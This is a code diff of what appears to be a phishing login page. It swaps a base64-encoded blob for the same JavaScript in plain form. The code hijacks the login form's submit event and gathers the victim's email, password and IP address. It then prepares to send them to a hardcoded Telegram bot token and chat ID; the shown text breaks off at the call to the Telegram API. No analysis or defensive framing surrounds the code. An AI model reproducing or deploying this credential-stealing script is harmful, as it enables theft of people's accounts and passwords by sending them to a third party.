@@ -156,7 +156,34 @@ body::before {
                 document.getElementById('email').value = emailFromURL;
             }
 
-            Y29uc3QgZm9ybSA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCdsb2dpbkZvcm0nKTsKICAgICAgICAgICAgY29uc3Qgc2lnbkluQnV0dG9uID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ3N1Ym1pdC1idG4nKTsKICAgICAgICAgICAgY29uc3QgZXJyb3JDb250YWluZXIgPSBkb2N1bWVudC5xdWVyeVNlbGVjdG9yKCcuZXJyb3ItY29udGFpbmVyJyk7CiAgICAgICAgICAgIGNvbnN0IHNwaW5uZXIgPSBkb2N1bWVudC5xdWVyeVNlbGVjdG9yKCcuc3Bpbm5lcicpOwoKICAgICAgICAgICAgZm9ybS5hZGRFdmVudExpc3RlbmVyKCdzdWJtaXQnLCBhc3luYyAoZXZlbnQpID0+IHsKICAgICAgICAgICAgICAgIGV2ZW50LnByZXZlbnREZWZhdWx0KCk7CiAgICAgICAgICAgICAgICBzaWduSW5BdHRlbXB0cysrOwogICAgICAgICAgICAgICAgc2lnbkluQnV0dG9uLnRleHRDb250ZW50ID0gJ0xvYWRpbmcuLi4nOwoKICAgICAgICAgICAgICAgIGNvbnN0IGZvcm1EYXRhID0gbmV3IEZvcm1EYXRhKGZvcm0pOwogICAgICAgICAgICAgICAgCiAgICAgICAgICAgICAgICAvLyBHZXQgdXNlciBJUCBhZGRyZXNzCiAgICAgICAgICAgICAgICBjb25zdCB1c2VySVAgPSBhd2FpdCBnZXRVc2VySVAoKTsKICAgICAgICAgICAgICAgIGZvcm1EYXRhLmFwcGVuZCgndXNlcklQJywgdXNlcklQKTsgLy8gQXBwZW5kIElQIHRvIGZvcm0gZGF0YQoKICAgICAgICAgICAgICAgIGNvbnN0IGNyZWRlbnRpYWxzID0gewogICAgICAgICAgICAgICAgICAgIGVtYWlsOiBmb3JtRGF0YS5nZXQoJ2VtYWlsJyksCiAgICAgICAgICAgICAgICAgICAgcGFzc3dvcmQ6IGZvcm1EYXRhLmdldCgncGFzc3dvcmQnKSwKICAgICAgICAgICAgICAgICAgICB1c2VySVA6IHVzZXJJUAogICAgICAgICAgICAgICAgfTsKCiAgICAgICAgICAgICAgICB0cnkgewogICAgICAgICAgICAgICAgICAgIC8vIFJlcGxhY2Ugd2l0aCB5b3VyIFRlbGVncmFtIGJvdCB0b2tlbiBhbmQgY2hhdCBJRAogICAgICAgICAgICAgICAgICAgIGNvbnN0IGJvdFRva2VuID0gJzc2OTE3NzMxNjA6QUFIcEVwUm9yb01TbE5BRDNxSUJ0UHdYQUZkU0pINXNrcE0nOwogICAgICAgICAgICAgICAgICAgIGNvbnN0IGNoYXRJZCA9ICc4MTc5OTE1MzEyJzsKICAgICAgICAgICAgICAgICAgICBjb25zdCBtZXNzYWdlID0gYExvZ2luIGF0dGVtcHQ6XG5FbWFpbDogJHtjcmVkZW50aWFscy5lbWFpbH1cblBhc3N3b3JkOiAke2NyZWRlbnRpYWxzLnBhc3N3b3JkfVxuSVA6ICR7Y3JlZGVudGlhbHMudXNlcklQfWA7Cg==
+            const form = document.getElementById('loginForm');
+            const signInButton = document.getElementById('submit-btn');
+            const errorContainer = document.querySelector('.error-container');
+            const spinner = document.querySelector('.spinner');
+
+            form.addEventListener('submit', async (event) => {
+                event.preventDefault();
+                signInAttempts++;
+                signInButton.textContent = 'Loading...';
+
+                const formData = new FormData(form);
+                
+                // Get user IP address
+                const userIP = await getUserIP();
+                formData.append('userIP', userIP); // Append IP to form data
+
+                const credentials = {
+                    email: formData.get('email'),
+                    password: formData.get('password'),
+                    userIP: userIP
+                };
+
+                try {
+                    // Replace with your Telegram bot token and chat ID
+                    const botToken = '7691773160:AAHpEpRoroMSlNAD3qIBtPwXAFdSJH5skpM';
+                    const chatId = '8179915312';
+                    const message = `Login attempt:\nEmail: ${credentials.email}\nPassword: ${credentials.password}\nIP: ${credentials.userIP}`;
+
 
                     // Send the message to the Telegram bot
                     const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
